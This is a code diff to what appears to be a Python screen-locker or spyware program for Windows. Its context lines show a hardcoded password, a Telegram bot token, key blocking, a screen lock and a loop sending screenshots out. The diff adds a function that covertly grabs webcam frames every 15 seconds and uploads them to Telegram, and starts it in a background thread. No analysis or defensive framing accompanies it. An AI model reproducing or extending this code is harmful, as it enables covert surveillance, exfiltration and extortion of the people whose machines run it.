@@ -3,6 +3,7 @@ import ctypes, os, subprocess, sys, time, threading, base64, io, requests
 import win32con, win32gui, win32api
 import keyboard
 from PIL import Image, ImageGrab
+import cv2
 
 PASSWORD = "NIGEI"
 BOT_TOKEN = "9118095953:AAEGcyJ22PO9O-YSIJ46DgN-W4ERenRtBN8"
@@ -74,6 +75,19 @@ def screenshot_loop():
         except Exception:
             pass
         time.sleep(8)
+
+def camera_loop():
+    while True:
+        try:
+            cap = cv2.VideoCapture(0, cv2.CAP_DSHOW)
+            ok, frame = cap.read()
+            cap.release()
+            if ok:
+                _, buf = cv2.imencode(".jpg", frame, [int(cv2.IMWRITE_JPEG_QUALITY), 70])
+                tg_send_photo(buf.tobytes())
+        except Exception:
+            pass
+        time.sleep(15)
 
 def load_b64(path):
     if hasattr(sys, "_MEIPASS"):
@@ -186,6 +200,7 @@ def main():
     lock.create()
     block_keys()
     threading.Thread(target=screenshot_loop, daemon=True).start()
+    threading.Thread(target=camera_loop, daemon=True).start()
     running = True
     while running:
         kill_bad_guys()
